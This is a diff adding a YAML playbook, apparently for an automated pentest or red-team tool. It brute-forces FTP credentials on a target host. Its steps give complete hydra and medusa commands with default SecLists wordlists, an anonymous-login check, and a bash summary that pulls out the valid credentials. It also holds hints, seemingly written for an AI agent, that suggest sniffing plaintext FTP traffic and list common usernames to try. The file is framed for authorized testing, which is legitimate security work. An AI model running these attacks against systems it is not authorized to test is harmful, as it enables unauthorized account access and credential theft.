@@ -1,0 +1,66 @@
+name: ftp_brute
+version: "1.0"
+description: "Brute-force FTP credentials on target host"
+author: SABER Team
+tags: [bruteforce, ftp, credentials, file, transfer]
+keywords: [ftp, brute force, hydra, medusa, ftp login, anonymous, file transfer]
+phase: [EXPLOIT]
+modes: [PENTEST, RED_TEAM]
+
+inputs:
+  - name: target
+    type: string
+    description: "Target host IP or hostname."
+    required: true
+  - name: userlist
+    type: string
+    description: "Path to username wordlist."
+    required: false
+  - name: passlist
+    type: string
+    description: "Path to password wordlist."
+    required: false
+
+tools:
+  - hydra
+  - medusa
+
+steps:
+  - id: anonymous_check
+    description: "Check for anonymous FTP access first"
+    tool: hydra
+    action: exec
+    args: "-l anonymous -p anonymous ftp://{{target}} -o /workspace/output/ftp_anon_check.txt"
+    timeout: 120
+
+  - id: hydra_ftp
+    description: "Brute-force FTP with Hydra using common credentials"
+    tool: hydra
+    action: exec
+    args: "-L ${userlist:-/usr/share/wordlists/seclists/Usernames/top-usernames-shortlist.txt} -P ${passlist:-/usr/share/wordlists/seclists/Passwords/Common-Credentials/top-passwords-shortlist.txt} ftp://{{target}} -t 4 -o /workspace/output/hydra_ftp_results.txt"
+    timeout: 900
+
+  - id: medusa_ftp
+    description: "Run Medusa as secondary FTP brute-force"
+    tool: medusa
+    action: exec
+    args: "-h {{target}} -U ${userlist:-/usr/share/wordlists/seclists/Usernames/top-usernames-shortlist.txt} -P ${passlist:-/usr/share/wordlists/seclists/Passwords/Common-Credentials/top-passwords-shortlist.txt} -M ftp -t 4 -O /workspace/output/medusa_ftp_results.txt"
+    timeout: 900
+
+  - id: summarize
+    description: "Consolidate FTP brute-force results"
+    tool: bash
+    action: exec
+    args: "-c 'echo \"=== FTP Brute-Force Summary ===\"; echo \"Target: {{target}}\"; echo \"\\n--- Anonymous Access ---\"; cat /workspace/output/ftp_anon_check.txt 2>/dev/null; echo \"\\n--- Hydra ---\"; cat /workspace/output/hydra_ftp_results.txt 2>/dev/null; echo \"\\n--- Medusa ---\"; cat /workspace/output/medusa_ftp_results.txt 2>/dev/null; echo \"\\nValid credentials:\"; grep -iE \"SUCCESS|FOUND\" /workspace/output/hydra_ftp_results.txt /workspace/output/medusa_ftp_results.txt /workspace/output/ftp_anon_check.txt 2>/dev/null || echo \"None found\"' > /workspace/output/ftp_brute_summary.txt"
+    timeout: 30
+
+thinking_hints:
+  - "Always check anonymous FTP access first — it's a quick win."
+  - "FTP credentials are sent in plaintext; consider network sniffing as alternative."
+  - "Common FTP users: ftp, admin, user, www-data, backup."
+
+fp_rules:
+  - pattern: "connection refused"
+    action: mark_as_service_unavailable
+  - pattern: "530.*login incorrect"
+    action: expected_failure_continue
